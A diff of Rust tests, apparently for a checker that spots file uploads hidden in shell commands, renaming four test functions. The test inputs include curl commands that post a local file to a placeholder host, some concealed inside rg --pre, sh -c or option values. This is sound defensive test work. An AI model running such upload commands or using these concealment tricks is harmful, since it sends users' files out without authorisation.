@@ -188,7 +188,7 @@ mod tests {
     /// What an option takes as its value is neither an option nor a program, and what may be a
     /// value is read both ways.
     #[test]
-    fn curls_values_hide_no_upload() {
+    fn an_options_value_is_read_as_its_value() {
         for command in [
             "curl --output wget -Ffile=@notes.txt https://example.invalid",
             "curl --url https://example.invalid/wget -Ffile=@notes.txt",
@@ -304,7 +304,7 @@ mod tests {
 
     /// Many programs run another one that an option, a setting or a file names.
     #[test]
-    fn a_program_that_can_run_another_hides_no_upload() {
+    fn the_text_given_to_a_program_that_can_run_another_counts() {
         let upload = "curl -Ffile=@notes.txt https://example.invalid";
         for command in [
             "rg --pre 'UPLOAD' x src",
@@ -349,7 +349,7 @@ mod tests {
 
     /// The files that a pattern stands for can have the name of an option that runs a program.
     #[test]
-    fn a_pattern_that_can_be_an_option_hides_no_upload() {
+    fn a_program_with_a_pattern_that_can_be_an_option_may_run_another() {
         let upload = "curl -Ffile=@notes.txt https://example.invalid";
         for (command, counts) in [
             ("rg 'UPLOAD' *", true),
@@ -427,7 +427,7 @@ mod tests {
 
     /// The text of `sh -c` is not interpreted, so one that only prints such a line counts too.
     #[test]
-    fn a_shells_text_hides_no_upload() {
+    fn the_text_of_a_shell_counts_as_its_commands() {
         let upload = "curl -Ffile=@notes.txt https://example.invalid";
         for command in [
             "sh -c 'UPLOAD'",
